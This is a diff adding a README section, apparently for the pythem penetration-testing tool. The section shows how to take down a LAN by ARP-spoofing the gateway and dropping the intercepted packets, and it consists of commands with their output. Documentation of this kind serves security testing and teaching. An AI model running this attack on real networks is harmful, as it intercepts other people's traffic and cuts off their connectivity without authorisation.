@@ -91,3 +91,16 @@
   pythem> brute-force url
   [+] Content URL bruter initialized.
 ```
+
+##DoS LAN NETWORK without deauthentication.
+
+```
+pythem> set interface wlan0
+pythem> set gateway 192.168.1.1
+pythem> arpspoof start
+[*] Iptables redefined
+[*] Setting the packet forwarding.
+[+] ARP spoofing initialized.
+pythem> dos mitmdrop
+[+] Man-in-the-middle packet dropping initialized.
+```
